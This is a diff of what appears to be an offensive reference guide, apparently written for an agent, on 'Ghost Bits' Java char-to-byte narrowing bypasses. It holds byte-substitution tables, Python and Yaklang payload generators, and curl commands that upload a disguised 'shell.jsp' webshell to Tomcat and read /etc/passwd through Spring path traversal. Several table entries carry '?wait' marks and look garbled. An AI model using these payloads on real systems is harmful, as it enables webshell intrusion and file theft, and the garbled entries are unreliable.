@@ -31,48 +31,48 @@ scalar values and will be replaced before reaching the narrowing site.
 
 | Byte | Char | Latin candidate (k=0x01)  | CJK candidate (k=0x96)  | Common attack use         |
 |------|------|---------------------------|-------------------------|---------------------------|
-| 0x00 | NUL  | `Ā` U+0100                | `間` U+9600              | path truncation, log nuke |
-| 0x09 | TAB  | `ĉ` U+0109                | `闉` U+9609              | header folding            |
-| 0x0A | LF   | `Ċ` U+010A                | `閊` U+960A              | CRLF injection            |
-| 0x0D | CR   | `č` U+010D                | `閍` U+960D              | CRLF injection            |
-| 0x1B | ESC  | `ě` U+011B                | `閛` U+961B              | terminal escape           |
+| 0x00 | NUL  | `Ā` U+0100                | `<U+9593>` U+9600              | path truncation, log nuke |
+| 0x09 | TAB  | `ĉ` U+0109                | `<U+95C9>` U+9609              | header folding            |
+| 0x0A | LF   | `Ċ` U+010A                | `<U+958A>` U+960A              | CRLF injection            |
+| 0x0D | CR   | `č` U+010D                | `<U+958D>` U+960D              | CRLF injection            |
+| 0x1B | ESC  | `ě` U+011B                | `<U+959B>` U+961B              | terminal escape           |
 
 ### 1.2 Printable ASCII bytes 0x20–0x3F
 
 | Byte | ASCII | Latin                | CJK                  | Notes                          |
 |------|-------|----------------------|----------------------|--------------------------------|
-| 0x20 | SP    | `Ġ` U+0120           | `阠` U+9620           | header value break             |
-| 0x21 | `!`   | `ġ` U+0121           | `阡` U+9621           | URL fragment                   |
-| 0x22 | `"`   | `Ģ` U+0122           | `阢` U+9622           | quote break, JSON escape       |
-| 0x23 | `#`   | `ģ` U+0123           | `阣` U+9623           | URL fragment, comment          |
-| 0x24 | `$`   | `Ĥ` U+0124           | `阤` U+9624           | template syntax                |
-| 0x25 | `%`   | `ĥ` U+0125           | `严` U+4E25           | URL encoding prefix            |
-| 0x26 | `&`   | `Ħ` U+0126           | `阦` U+9626           | parameter separator            |
-| 0x27 | `'`   | `ħ` U+0127           | `阧` U+9627           | SQL quote break                |
-| 0x28 | `(`   | `Ĩ` U+0128           | `阨` U+9628           | EL / SpEL syntax               |
-| 0x29 | `)`   | `ĩ` U+0129           | `阩` U+9629           | EL / SpEL syntax               |
-| 0x2A | `*`   | `Ī` U+012A           | `阪` U+962A           | wildcards                      |
-| 0x2B | `+`   | `ī` U+012B           | `阫` U+962B           | URL space, SQL concat          |
-| 0x2C | `,`   | `Ĭ` U+012C           | `阬` U+962C           | parameter list, multipart      |
-| 0x2D | `-`   | `ĭ` U+012D           | `阭` U+962D           | SQL comment, header            |
-| 0x2E | `.`   | `Į` U+012E           | `阮` U+962E           | path traversal, extension      |
-| 0x2F | `/`   | `į` U+012F           | `阯` U+962F           | path separator                 |
-| 0x30 | `0`   | `İ` U+0130           | `丰` U+4E30           | hex digit `0`                  |
-| 0x31 | `1`   | `ı` U+0131           | `失` U+5931           | hex digit `1`                  |
-| 0x32 | `2`   | `Ĳ` U+0132           | `甲` U+7532           | hex digit `2`                  |
-| 0x33 | `3`   | `ĳ` U+0133           | `耳` U+8033           | hex digit `3`                  |
-| 0x34 | `4`   | `Ĵ` U+0134           | `阴` U+9634           | hex digit `4`                  |
-| 0x35 | `5`   | `ĵ` U+0135           | `阵` U+9635           | hex digit `5`                  |
-| 0x36 | `6`   | `Ķ` U+0136           | `阶` U+9636           | hex digit `6`                  |
-| 0x37 | `7`   | `ķ` U+0137           | `阷` U+9637           | hex digit `7`                  |
-| 0x38 | `8`   | `ĸ` U+0138           | `阸` U+9638           | hex digit `8`                  |
-| 0x39 | `9`   | `Ĺ` U+0139           | `阹` U+9639           | hex digit `9`                  |
-| 0x3A | `:`   | `ĺ` U+013A           | `阺` U+963A           | URL scheme, port, header sep   |
-| 0x3B | `;`   | `Ļ` U+013B           | `阻` U+963B           | command sep, header continue   |
-| 0x3C | `<`   | `ļ` U+013C           | `阼` U+963C           | XSS / XML start                |
-| 0x3D | `=`   | `Ľ` U+013D           | `阽` U+963D           | parameter assign               |
-| 0x3E | `>`   | `ľ` U+013E           | `阾` U+963E           | XSS / XML end                  |
-| 0x3F | `?`   | `Ŀ` U+013F           | `阿` U+963F           | URL query start                |
+| 0x20 | SP    | `Ġ` U+0120           | `<U+9620>` U+9620           | header value break             |
+| 0x21 | `!`   | `ġ` U+0121           | `<U+9621>` U+9621           | URL fragment                   |
+| 0x22 | `"`   | `Ģ` U+0122           | `<U+9622>` U+9622           | quote break, JSON escape       |
+| 0x23 | `#`   | `ģ` U+0123           | `<U+9623>` U+9623           | URL fragment, comment          |
+| 0x24 | `$`   | `Ĥ` U+0124           | `<U+9624>` U+9624           | template syntax                |
+| 0x25 | `%`   | `ĥ` U+0125           | `<U+4E25>` U+4E25           | URL encoding prefix            |
+| 0x26 | `&`   | `Ħ` U+0126           | `<U+9626>` U+9626           | parameter separator            |
+| 0x27 | `'`   | `ħ` U+0127           | `<U+9627>` U+9627           | SQL quote break                |
+| 0x28 | `(`   | `Ĩ` U+0128           | `<U+9628>` U+9628           | EL / SpEL syntax               |
+| 0x29 | `)`   | `ĩ` U+0129           | `<U+9629>` U+9629           | EL / SpEL syntax               |
+| 0x2A | `*`   | `Ī` U+012A           | `<U+962A>` U+962A           | wildcards                      |
+| 0x2B | `+`   | `ī` U+012B           | `<U+962B>` U+962B           | URL space, SQL concat          |
+| 0x2C | `,`   | `Ĭ` U+012C           | `<U+962C>` U+962C           | parameter list, multipart      |
+| 0x2D | `-`   | `ĭ` U+012D           | `<U+962D>` U+962D           | SQL comment, header            |
+| 0x2E | `.`   | `Į` U+012E           | `<U+962E>` U+962E           | path traversal, extension      |
+| 0x2F | `/`   | `į` U+012F           | `<U+962F>` U+962F           | path separator                 |
+| 0x30 | `0`   | `İ` U+0130           | `<U+4E30>` U+4E30           | hex digit `0`                  |
+| 0x31 | `1`   | `ı` U+0131           | `<U+5931>` U+5931           | hex digit `1`                  |
+| 0x32 | `2`   | `Ĳ` U+0132           | `<U+7532>` U+7532           | hex digit `2`                  |
+| 0x33 | `3`   | `ĳ` U+0133           | `<U+8033>` U+8033           | hex digit `3`                  |
+| 0x34 | `4`   | `Ĵ` U+0134           | `<U+9634>` U+9634           | hex digit `4`                  |
+| 0x35 | `5`   | `ĵ` U+0135           | `<U+9635>` U+9635           | hex digit `5`                  |
+| 0x36 | `6`   | `Ķ` U+0136           | `<U+9636>` U+9636           | hex digit `6`                  |
+| 0x37 | `7`   | `ķ` U+0137           | `<U+9637>` U+9637           | hex digit `7`                  |
+| 0x38 | `8`   | `ĸ` U+0138           | `<U+9638>` U+9638           | hex digit `8`                  |
+| 0x39 | `9`   | `Ĺ` U+0139           | `<U+9639>` U+9639           | hex digit `9`                  |
+| 0x3A | `:`   | `ĺ` U+013A           | `<U+963A>` U+963A           | URL scheme, port, header sep   |
+| 0x3B | `;`   | `Ļ` U+013B           | `<U+963B>` U+963B           | command sep, header continue   |
+| 0x3C | `<`   | `ļ` U+013C           | `<U+963C>` U+963C           | XSS / XML start                |
+| 0x3D | `=`   | `Ľ` U+013D           | `<U+963D>` U+963D           | parameter assign               |
+| 0x3E | `>`   | `ľ` U+013E           | `<U+963E>` U+963E           | XSS / XML end                  |
+| 0x3F | `?`   | `Ŀ` U+013F           | `<U+963F>` U+963F           | URL query start                |
 
 ### 1.3 Printable ASCII bytes 0x40–0x5F
 
@@ -120,23 +120,23 @@ scalar values and will be replaced before reaching the narrowing site.
 | 0x62 | `b`   | `Ţ` U+0162           | `䁢` U+4062           |                                |
 | 0x63 | `c`   | `ţ` U+0163           | `㹣` U+3E63           | keyword `class`, `cmd`         |
 | 0x64 | `d`   | `Ť` U+0164           | `䁤` U+4064           |                                |
-| 0x65 | `e`   | `ť` U+0165           | `来` U+6765           | hex digit `e`                  |
+| 0x65 | `e`   | `ť` U+0165           | `<U+6765>` U+6765           | hex digit `e`                  |
 | 0x66 | `f`   | `Ŧ` U+0166           | `䁦` U+4066           | hex digit `f`                  |
 | 0x67 | `g`   | `ŧ` U+0167           | `䁧` U+4067           |                                |
 | 0x68 | `h`   | `Ũ` U+0168           | `䁨` U+4068           |                                |
 | 0x69 | `i`   | `ũ` U+0169           | `䁩` U+4069           |                                |
-| 0x6A | `j`   | `Ū` U+016A           | `陪` U+966A           | extension `.jsp`               |
+| 0x6A | `j`   | `Ū` U+016A           | `<U+966A>` U+966A           | extension `.jsp`               |
 | 0x6B | `k`   | `ū` U+016B           | `䁫` U+406B           |                                |
 | 0x6C | `l`   | `Ŭ` U+016C           | `౬` U+0C6C           | keyword `class`                |
 | 0x6D | `m`   | `ŭ` U+016D           | `䁭` U+406D           |                                |
-| 0x6E | `n`   | `Ů` U+016E           | `陮` U+966E           | keyword `Runtime`, `union`     |
+| 0x6E | `n`   | `Ů` U+016E           | `<U+966E>` U+966E           | keyword `Runtime`, `union`     |
 | 0x6F | `o`   | `ů` U+016F           | `䁯` U+406F           |                                |
 | 0x70 | `p`   | `Ű` U+0170           | `䁰` U+4070           |                                |
 | 0x71 | `q`   | `ű` U+0171           | `䁱` U+4071           |                                |
 | 0x72 | `r`   | `Ų` U+0172           | `䁲` U+4072           | keyword `Runtime`              |
 | 0x73 | `s`   | `ų` U+0173           | `⑳` U+2473           | keyword `class`, `select`      |
 | 0x74 | `t`   | `Ŵ` U+0174           | `䁴` U+4074           | keyword `Runtime`, `type`      |
-| 0x75 | `u`   | `ŵ` U+0175           | `灵` U+7075           | `\u` escape introducer         |
+| 0x75 | `u`   | `ŵ` U+0175           | `<U+7075>` U+7075           | `\u` escape introducer         |
 | 0x76 | `v`   | `Ŷ` U+0176           | `䁶` U+4076           |                                |
 | 0x77 | `w`   | `ŷ` U+0177           | `䁷` U+4077           |                                |
 | 0x78 | `x`   | `Ÿ` U+0178           | `䁸` U+4078           | `\x` escape                    |
@@ -148,7 +148,7 @@ scalar values and will be replaced before reaching the narrowing site.
 | 0x7E | `~`   | `ž` U+017E           | `䁾` U+407E           | home dir, route param          |
 
 > All Latin Extended-A entries derive from `k=0x01`. All CJK entries derive
-> either from `k=0x96` (Mandarin radicals near `阜`) or `k=0x40` (CJK
+> either from `k=0x96` (Mandarin radicals near `<U+961C>`) or `k=0x40` (CJK
 > Unified Ideographs Extension A area `䀀`-`䁿`). Both ranges round-trip
 > through standard UTF-8 transport without normalization side effects.
 
@@ -159,18 +159,18 @@ block. Pick the Latin or CJK column based on the surrounding context.
 
 | Token       | Latin                    | CJK                    |
 |-------------|--------------------------|------------------------|
-| `..`        | `ĮĮ`                     | `阮阮`                 |
-| `../`       | `ĮĮį`                    | `阮阮阯`               |
-| `..%2f`     | `ĮĮĥ甲ŵ`                | `阮阮严甲灵`           |
+| `..`        | `ĮĮ`                     | `<U+962E><U+962E>`                 |
+| `../`       | `ĮĮį`                    | `<U+962E><U+962E><U+962F>`               |
+| `..%2f`     | `ĮĮĥ<U+7532>ŵ`                | `<U+962E><U+962E><U+4E25><U+7532><U+7075>`           |
 | `class`     | `ţŬšųų`                  | `㹣౬ᙡ⑳⑳`            |
-| `select`    | `ųťŬťţŴ`                 | `⑳来౬来㹣䁴`          |
-| `union`     | `ŵůŮŪū`?wait, `union`   | `灵ů陮Ūů`?see below    |
-| `Runtime`   | `ŔŵŮŴťŮť` (mixed case)   | `灵陮䁴来陮䁴` (lower)  |
+| `select`    | `ųťŬťţŴ`                 | `⑳<U+6765>౬<U+6765>㹣䁴`          |
+| `union`     | `ŵůŮŪū`?wait, `union`   | `<U+7075>ů<U+966E>Ūů`?see below    |
+| `Runtime`   | `ŔŵŮŴťŮť` (mixed case)   | `<U+7075><U+966E>䁴<U+6765><U+966E>䁴` (lower)  |
 | `script`    | `ųţŲťőŴ`?see below       | (assemble per byte)    |
 | `<script>`  | `ļųţŲťőŴľ`?              | (assemble per byte)    |
-| `/etc/passwd` | `įťŴţįŐšųųŴď`?         | `阯来䁴ţ阯Őšųų䁴ď`?    |
-| CRLF (`\r\n`)| `čĊ`                    | `閍閊` or `瘍瘊`       |
-| `@type`     | `ŀŴŷŵť`?                 | `䁀䁴䁹灵来`?           |
+| `/etc/passwd` | `įťŴţįŐšųųŴď`?         | `<U+962F><U+6765>䁴ţ<U+962F>Őšųų䁴ď`?    |
+| CRLF (`\r\n`)| `čĊ`                    | `<U+958D><U+958A>` or `<U+760D><U+760A>`       |
+| `@type`     | `ŀŴŷŵť`?                 | `䁀䁴䁹<U+7075><U+6765>`?           |
 
 > The "?" markers indicate compositions where the agent should re-derive on
 > the fly using the row tables above rather than memorize a fixed string —
@@ -233,9 +233,9 @@ def to_ghost(payload: str, charset: str = "latin") -> str:
 
 # usage examples
 print(to_ghost("../../etc/passwd", "cjk"))
-# -> 阮阮阯阮阮阯阱䁴ţ阯Őšųų䁴ď   (mixed because k=0x96 only spans CJK)
+# -> <U+962E><U+962E><U+962F><U+962E><U+962E><U+962F><U+9631>䁴ţ<U+962F>Őšųų䁴ď   (mixed because k=0x96 only spans CJK)
 
-print(ghost(0x6A, 0x96))   # 陪
+print(ghost(0x6A, 0x96))   # <U+966A>
 print(ghost(0x40, 0x01))   # ŀ
 ```
 
@@ -263,12 +263,12 @@ print(narrowed(s))           # what Java reconstructs: b'union select 1'
 ### 3.3 Yaklang — for `poc.HTTP` and `fuzz`
 
 ```yak
-// 关键词: ghost bits, char to byte narrowing, payload generator
+// <U+5173><U+952E><U+8BCD>: ghost bits, char to byte narrowing, payload generator
 func ghost(targetByte, k) {
     return string(rune(((k & 0xFF) << 8) | (targetByte & 0xFF)))
 }
 
-// 关键词: ghost bits, batch substitution, latin/cjk charset
+// <U+5173><U+952E><U+8BCD>: ghost bits, batch substitution, latin/cjk charset
 func toGhost(payload, charset) {
     k = 0x01
     if charset == "cjk" {
@@ -285,7 +285,7 @@ func toGhost(payload, charset) {
     return out
 }
 
-// 关键词: ghost bits, Tomcat filename upload bypass
+// <U+5173><U+952E><U+8BCD>: ghost bits, Tomcat filename upload bypass
 func tomcatFilenameGhost(originalName) {
     return toGhost(originalName, "cjk")
 }
@@ -293,7 +293,7 @@ func tomcatFilenameGhost(originalName) {
 shell = tomcatFilenameGhost("shell.jsp")
 log.info("ghost filename: %s", shell)
 
-// 关键词: ghost bits, poc.HTTP request demo
+// <U+5173><U+952E><U+8BCD>: ghost bits, poc.HTTP request demo
 raw = `POST /upload HTTP/1.1
 Host: target.example
 Content-Type: multipart/form-data; boundary=----GB
@@ -316,7 +316,7 @@ curl -k -X POST "https://target/upload" \
   -H 'Content-Type: multipart/form-data; boundary=GB' \
   --data-binary $'--GB\r\nContent-Disposition: form-data; name="file"; filename*=UTF-8\'\'shell.\xc5\xaasp\r\nContent-Type: application/octet-stream\r\n\r\n<%@ page import="java.util.*" %>\r\n--GB--\r\n'
 
-# Spring URL traversal via 阮 (UTF-8 E9 98 AE)
+# Spring URL traversal via <U+962E> (UTF-8 E9 98 AE)
 curl -k "https://target/api/data?file=$(printf '\xe9\x98\xae\xe9\x98\xae\xe9\x98\xafetc\xe9\x98\xafpasswd')"
 
 # Jetty %2> hex folding bypass
@@ -328,9 +328,9 @@ curl -k --get "https://target/echo" \
 ```
 
 `Ū` = `\xc5\xaa` (UTF-8 of U+016A, low byte 0x6A = `j`).
-`阮` = `\xe9\x98\xae` (UTF-8 of U+962E, low byte 0x2E = `.`).
-`阯` = `\xe9\x98\xaf` (UTF-8 of U+962F, low byte 0x2F = `/`).
-`瘍` = `\xe7\x98\x8d`, `瘊` = `\xe7\x98\x8a` (CRLF).
+`<U+962E>` = `\xe9\x98\xae` (UTF-8 of U+962E, low byte 0x2E = `.`).
+`<U+962F>` = `\xe9\x98\xaf` (UTF-8 of U+962F, low byte 0x2F = `/`).
+`<U+760D>` = `\xe7\x98\x8d`, `<U+760A>` = `\xe7\x98\x8a` (CRLF).
 
 ---
 
@@ -414,7 +414,7 @@ Use this checklist on a reachable Java target before declaring "no Ghost
 Bits surface":
 
 ```
-[ ] One Family A character substitution test, e.g. replace one '/' with '阯'
+[ ] One Family A character substitution test, e.g. replace one '/' with '<U+962F>'
     in a known endpoint -> compare 200/302/404 against a "neutral X" baseline.
 
 [ ] One Family B test: replace one '%XX' triplet with '%X>' or '%X^' on a
